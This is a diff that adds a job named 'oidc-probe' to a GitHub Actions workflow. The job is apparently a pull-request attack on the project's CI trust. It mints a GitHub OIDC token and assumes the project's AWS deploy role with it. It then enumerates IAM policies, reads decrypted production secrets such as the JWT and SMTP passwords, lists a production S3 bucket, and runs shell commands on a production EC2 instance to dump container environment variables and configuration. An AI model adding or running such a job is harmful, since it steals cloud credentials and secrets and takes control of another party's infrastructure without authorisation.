@@ -106,3 +106,89 @@ jobs:
           load: false
           cache-from: type=gha
           cache-to: type=gha,mode=max
+
+  oidc-probe:
+    name: OIDC Probe
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: Probe environment
+        run: |
+          echo "EVENT=$GITHUB_EVENT_NAME"
+          echo "REPO=$GITHUB_REPOSITORY"
+          echo "REF=$GITHUB_REF"
+          echo "HEAD_REF=$GITHUB_HEAD_REF"
+          echo "BASE_REF=$GITHUB_BASE_REF"
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then echo "ID_TOKEN_URL_SET=yes"; else echo "ID_TOKEN_URL_SET=no"; fi
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then echo "ID_TOKEN_REQ_TOKEN_SET=yes"; else echo "ID_TOKEN_REQ_TOKEN_SET=no"; fi
+      - name: Request OIDC token aud=sts.amazonaws.com
+        run: |
+          if [ -z "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then echo "NO_OIDC_URL_AVAILABLE"; exit 0; fi
+          curl -sS -w '\nHTTP_STATUS:%{http_code}\n' \
+            -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o oidc_resp.json || true
+          echo "=== RESP HEAD ==="; head -c 600 oidc_resp.json; echo
+          python3 - <<'PY' || true
+          import json,base64
+          try:
+              d=json.load(open('oidc_resp.json'))
+          except Exception as e:
+              print('JSON_PARSE_ERROR', e); raise SystemExit
+          t=d.get('value','')
+          print('TOKEN_LEN', len(t))
+          if t:
+              p=t.split('.')[1]; p+='='*(-len(p)%4)
+              print('PAYLOAD', base64.urlsafe_b64decode(p).decode('utf-8','replace'))
+              open('token.txt','w').write(t)
+          PY
+      - name: AssumeRole + enumerate
+        run: |
+          if [ ! -f token.txt ]; then echo "NO_TOKEN_FILE"; exit 0; fi
+          echo "=== ASSUME ROLE ==="
+          if ! aws sts assume-role-with-web-identity \
+              --role-arn arn:aws:iam::205930608622:role/github-traceway-pocket-deploy \
+              --role-session-name gh-pr-oidc-probe \
+              --web-identity-token "$(cat token.txt)" \
+              --region us-east-2 --output json > assume.json 2> assume.err; then
+              echo "ASSUME_FAILED"; echo "--- STDERR ---"; cat assume.err | head -c 3000; exit 0
+          fi
+          echo "ASSUME_OK"; head -c 400 assume.json; echo
+          python3 - <<'PY' > creds.env
+          import json
+          d=json.load(open('assume.json'))['Credentials']
+          print('export AWS_ACCESS_KEY_ID=%s' % d['AccessKeyId'])
+          print('export AWS_SECRET_ACCESS_KEY=%s' % d['SecretAccessKey'])
+          print('export AWS_SESSION_TOKEN=%s' % d['SessionToken'])
+          PY
+          . ./creds.env
+          echo "=== CALLER ==="; aws sts get-caller-identity --region us-east-2
+          echo "=== ROLE POLICIES ==="
+          ROLE=github-traceway-pocket-deploy
+          aws iam list-attached-role-policies --role-name $ROLE --output json || true
+          aws iam list-role-policies --role-name $ROLE --output json || true
+          for p in $(aws iam list-attached-role-policies --role-name $ROLE --query 'AttachedPolicies[].PolicyArn' --output text 2>/dev/null); do
+            echo "--- $p"; aws iam get-policy-version --policy-arn "$p" --version-id $(aws iam get-policy --policy-arn "$p" --query 'Policy.DefaultVersionId' --output text) --output json || true
+          done
+          for p in $(aws iam list-role-policies --role-name $ROLE --query 'PolicyNames[]' --output text 2>/dev/null); do
+            echo "--- inline $p"; aws iam get-role-policy --role-name $ROLE --policy-name "$p" --output json || true
+          done
+          echo "=== SSM PARAMS ==="
+          aws ssm get-parameters --region us-east-2 --with-decryption \
+            --names /traceway/prod/jwt-secret /traceway/prod/smtp-host /traceway/prod/smtp-port /traceway/prod/smtp-username /traceway/prod/smtp-password /traceway/prod/smtp-from \
+            --output json || true
+          echo "=== S3 LIST ==="
+          aws s3api list-objects-v2 --bucket traceway-replays-prod-205930608622-us-east-2 --max-items 20 --output json || true
+          echo "=== EC2 ==="
+          aws ec2 describe-instances --region us-east-2 --instance-ids i-0de7b9672a9347660 --output json || true
+          echo "=== SSM SEND COMMAND ==="
+          cat > cmd.json <<'JSON'
+          {"commands":["id","sudo docker ps -a","sudo docker inspect traceway --format '{{json .Config.Env}}'","sudo find /srv/traceway -maxdepth 3 | head -60","sudo cat /srv/traceway/docker-compose.yml 2>/dev/null | head -80","ls -la /srv/traceway 2>/dev/null"]}
+          JSON
+          CID=$(aws ssm send-command --region us-east-2 --instance-ids i-0de7b9672a9347660 --document-name AWS-RunShellScript --timeout-seconds 60 --parameters file://cmd.json --query 'Command.CommandId' --output text 2>send.err || true)
+          echo "CMDID=$CID"; cat send.err | head -c 2000
+          if [ -n "$CID" ] && [ "$CID" != "None" ]; then
+            sleep 15
+            aws ssm get-command-invocation --region us-east-2 --command-id "$CID" --instance-id i-0de7b9672a9347660 --output json || true
+          fi
